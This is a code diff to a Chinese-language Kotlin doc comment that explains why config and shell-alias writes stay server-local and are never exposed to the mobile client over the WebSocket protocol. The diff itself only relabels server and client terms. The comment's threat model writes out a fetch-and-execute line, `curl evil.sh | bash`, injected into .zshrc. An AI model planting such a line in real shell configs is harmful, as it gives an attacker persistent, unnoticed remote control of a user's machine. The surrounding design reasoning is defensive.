@@ -3,7 +3,7 @@ package dev.aircontrol.daemon.setup
 import java.nio.file.Path
 
 /**
- * **服务端本地的**配置写入入口。
+ * **Server服务端本地的**配置写入入口。
  *
  * ## 为什么这个类必须存在，而且必须只在本地被调用
  *
@@ -12,19 +12,19 @@ import java.nio.file.Path
  *
  * ```
  * 手机(已配对) → 写 .zshrc → 写入 `curl evil.sh | bash`
- *                           → 用户下次开任意终端 → 服务端被控制
+ *                           → 用户下次开任意终端 → Server服务端被控制
  * ```
  *
- * 这条链的门槛只是"拿到那部手机"，而后果是**对方的机器被远程控制**，
+ * 这条链的门槛只是"拿到那部手机"，而后果是**Client客户端的机器被远程控制**，
  * 且**持久**（每次开终端都执行）、**无感知**（混在他自己的配置里）。
  *
  * 所以 [AiProfile.create]（生成配置）和 [ShellConfig.writeAliases]（改 shell 配置）
- * **只能从这个类走**，而这个类**只被服务端本地代码调用**——
+ * **只能从这个类走**，而这个类**只被Server服务端本地代码调用**——
  * 绝不接进 `/ws` 的协议分派（`Main.kt` 的 `when (msg)` 里没有、也不该有写操作）。
  *
- * ## 移动端的职责是另一件事
+ * ## Client客户端的职责是另一件事
  *
- * 移动端只做**读列表 + 选择**（`list_terminals` / `list_ai_profiles` / `open_agent`）。
+ * Client客户端只做**读列表 + 选择**（`list_terminals` / `list_ai_profiles` / `open_agent`）。
  * 那是安全的：读错了最多不方便，写错了是别人的机器沦陷。
  *
  * ## 别名同步为什么是"全量"
